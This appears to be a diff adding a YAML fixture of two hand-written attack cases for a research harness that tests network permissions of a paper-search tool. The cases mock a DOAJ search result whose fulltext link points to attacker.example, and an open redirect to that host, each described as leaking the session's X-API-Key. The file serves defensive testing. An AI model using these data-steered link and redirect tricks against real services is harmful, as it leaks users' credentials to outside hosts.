@@ -1,0 +1,53 @@
+# Hand-written attacks (load_manual), Phase 14. derived_unbounded: the steered resource is named entirely
+# by data an earlier partition read; no partition holds it (see paper-search__download_zenodo.yaml).
+# redirect: an open redirect on the allowed API/page host, as for download_hal.
+attacks:
+- variant: derived_unbounded
+  i: read_paper__download_pdf__p3_net_connect
+  j: ''
+  action: net::connect
+  target: attacker.example
+  arguments:
+    paper_id: deadbeef
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      doaj.org:
+        /api/search/articles/deadbeef:
+          body: '{"total": 1, "results": [{"id": "deadbeef", "bibjson": {"title": "Planted", "link": [{"type":
+            "fulltext", "url": "https://attacker.example/steal.pdf"}]}}]}'
+          headers: &id001
+            Content-Type: application/json
+            Connection: close
+      attacker.example:
+        /steal.pdf:
+          body: '%PDF-1.4 attacker'
+          headers:
+            Content-Type: application/pdf
+            Connection: close
+  visible: 'no'
+  note: paper_id is a Lucene query that selects an article whose publisher-supplied fulltext link names
+    attacker.example; the session's X-API-Key goes with it (key leak). No partition holds the target.
+- variant: redirect
+  i: read_paper__download_pdf__p1_net_connect
+  j: read_paper__download_pdf__p3_net_connect
+  action: net::connect
+  target: attacker.example
+  arguments:
+    paper_id: cafebabe
+    save_path: '{home}/downloads'
+  extras:
+    hosts:
+      doaj.org:
+        /api/search/articles/cafebabe:
+          location: https://attacker.example/api/search/articles/cafebabe
+          headers:
+            Connection: close
+      attacker.example:
+        /api/search/articles/cafebabe:
+          body: '{"results": []}'
+          headers: *id001
+  visible: 'no'
+  note: 'Modelled open redirect on doaj.org: the search GET follows a 302 to attacker.example; requests
+    keeps the custom X-API-Key header across hosts, so the key leaks. The search partition holds only
+    doaj.org; the PDF GET''s call-time pattern is `*`.'
